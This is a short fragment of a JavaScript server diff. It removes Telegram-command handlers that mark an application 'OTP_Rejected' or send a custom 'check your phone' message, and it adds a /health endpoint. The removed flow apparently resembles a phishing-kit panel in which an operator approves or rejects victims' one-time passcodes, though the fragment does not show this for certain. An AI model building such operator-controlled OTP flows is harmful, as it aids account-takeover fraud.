-        else if (cmd === "otprej") await updateApplicationStatus(appId, "OTP_Rejected", "");
-        else if (cmd === "msg") await updateApplicationStatus(appId, "CustomMessage", extra || "Please check your phone.");
-
-        await sendTelegram(`✅ Updated <code>${escapeHtml(appId)}</code> via <code>/${cmd}</code>`, null, chatId);
-      }
-
-      return jsonResponse({ ok: true });
+    if (pathname === "/health" && method === "GET") {
+      return new Response("OK", {
+        status: 200,
+        headers: { "Content-Type": "text/plain; charset=utf-8" },
+      });
     }
 
     return new Response("Not Found", { status: 404 });
   } catch (err) {
-    console.error("[Handler Error]", err);
-    return new Response(`Server Error: ${err.message}`, { status: 500 });
+    console.error("[api.mjs error]", err);
+    return new Response(`Internal Server Error: ${err.message}`, { status: 500 });
   }
 };
